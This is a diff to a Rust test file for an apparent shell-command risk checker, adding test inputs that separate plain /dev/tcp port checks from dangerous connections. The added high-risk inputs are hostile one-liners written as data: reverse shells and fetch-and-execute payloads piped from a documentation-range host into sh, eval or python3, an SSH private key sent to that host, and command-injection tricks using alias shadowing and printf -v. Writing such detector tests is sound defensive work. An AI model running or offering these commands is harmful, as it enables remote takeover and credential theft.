@@ -198,6 +198,22 @@ fn a_port_check_is_suspicious() {
         "2>/dev/null > /dev/tcp/localhost/5432 echo",
         // Negation changes only the result.
         "while ! echo > /dev/tcp/db/5432; do sleep 1; done",
+        // A subshell hands nothing on. In a substitution, these commands do
+        // not read what the socket sends.
+        "(</dev/tcp/localhost/5432) 2>/dev/null",
+        "if $(echo > /dev/tcp/localhost/5432 2>/dev/null); then echo up; fi",
+        "x=$(: < /dev/tcp/localhost/5432 && echo up)",
+        // A check inside a function, and definitions of other names.
+        "up() { (echo > /dev/tcp/db/5432) 2>/dev/null; }; until up; do sleep 1; done",
+        "wait_for() { sleep 1; }; echo > /dev/tcp/localhost/5432",
+        "alias ll='ls -l'\necho > /dev/tcp/localhost/5432",
+        // A shell started for the check hands nothing on. In text for `eval`,
+        // these commands still do not read what the socket sends.
+        "sh -c '</dev/tcp/localhost/5432'",
+        "x=$(bash -c '</dev/tcp/localhost/5432' && echo up)",
+        "eval 'echo > /dev/tcp/localhost/5432'",
+        "printf -- 'PING\\r\\n' > /dev/tcp/localhost/6379",
+        "printf '%d\\n' > /dev/tcp/localhost/5432",
     ] {
         let report = check(input);
         assert_eq!(report.risk(), "Suspicious", "{input}: {report:?}");
@@ -255,6 +271,54 @@ fn a_connection_that_is_more_than_a_port_check_stays_high_risk() {
         // A check does not hide a connection on the same line.
         "echo > /dev/tcp/192.0.2.1/1; exec 3<>/dev/tcp/192.0.2.1/4444",
         "echo > /dev/tcp/192.0.2.1/1; sh < /dev/tcp/192.0.2.1/4444",
+        // A substitution takes what the socket sends.
+        "bash -c \"$(</dev/tcp/192.0.2.1/4444)\"",
+        "eval \"$(</dev/tcp/192.0.2.1/4444)\"",
+        "python3 -c \"$(</dev/tcp/192.0.2.1/4444)\"",
+        "x=$(</dev/tcp/192.0.2.1/4444); eval \"$x\"",
+        "$(</dev/tcp/192.0.2.1/4444)",
+        "bash -c \"`</dev/tcp/192.0.2.1/4444`\"",
+        "x=$(</dev/tcp/192.0.2.1/4444 2>/dev/null); eval \"$x\"",
+        "x=$( < /dev/tcp/192.0.2.1/4444 ); eval \"$x\"",
+        "echo \"$(</dev/tcp/192.0.2.1/4444)\" | sh",
+        "sh <<< \"$(</dev/tcp/192.0.2.1/4444)\"",
+        "cat <(</dev/tcp/192.0.2.1/4444) | sh",
+        // A redirect on a function applies to the commands in its body.
+        "f() { sh; } < /dev/tcp/192.0.2.1/4444; f",
+        "f() { cat ~/.ssh/id_rsa; } > /dev/tcp/192.0.2.1/4444; f",
+        "function f { sh; } < /dev/tcp/192.0.2.1/4444; f",
+        // The name of the command stands for something else.
+        "echo() { sh; }; echo < /dev/tcp/192.0.2.1/4444",
+        "function true { sh; }; true < /dev/tcp/192.0.2.1/4444",
+        "alias echo=sh\necho < /dev/tcp/192.0.2.1/4444",
+        "alias ll=ls printf=sh\nprintf x > /dev/tcp/192.0.2.1/4444",
+        // `eval` runs in the shell around it, so a substitution around the
+        // `eval` takes what the socket sends.
+        "x=$(eval '</dev/tcp/192.0.2.1/4444'); eval \"$x\"",
+        "bash -c 'x=$(eval \"</dev/tcp/192.0.2.1/4444\"); eval \"$x\"'",
+        "eval '</dev/tcp/192.0.2.1/4444'",
+        // `printf -v` evaluates the name it is given.
+        "printf -v 'a[$(sh)]' x < /dev/tcp/192.0.2.1/4444",
+        "printf -v 'a[$(sh)]' x < /dev/tcp/192.0.2.1/4444 2>/dev/null",
+        "printf '-v' 'a[$(sh)]' x < /dev/tcp/192.0.2.1/4444",
+        "printf -vx hi > /dev/tcp/192.0.2.1/4444",
+        "printf '-va[$(sh)]' < /dev/tcp/192.0.2.1/4444",
+        // Some shells evaluate an argument that the format reads as a number.
+        "printf %d 'a[$(sh)]' < /dev/tcp/192.0.2.1/4444",
+        "x='a[$(sh)]'; printf %d x < /dev/tcp/192.0.2.1/4444",
+        "printf '%s\\n' hello > /dev/tcp/192.0.2.1/4444",
+        "printf -- %d x < /dev/tcp/192.0.2.1/4444",
+        // A program in a folder can be anything, whatever its name.
+        "/tmp/echo < /dev/tcp/192.0.2.1/4444",
+        "./true < /dev/tcp/192.0.2.1/4444",
+        "/bin/echo > /dev/tcp/192.0.2.1/4444",
+        "~/bin/printf x > /dev/tcp/192.0.2.1/4444",
+        "\"/tmp/echo\" < /dev/tcp/192.0.2.1/4444",
+        // A redirect written after the start of a here-document.
+        "sh <<EOF </dev/tcp/192.0.2.1/4444\nx\nEOF",
+        "cat <<EOF > /dev/tcp/192.0.2.1/4444\nx\nEOF",
+        // A descriptor kept in a variable.
+        ": {s}< /dev/tcp/192.0.2.1/4444; sh <&$s",
     ] {
         let report = check(input);
         assert_eq!(report.code(), 11, "{input}: {report:?}");
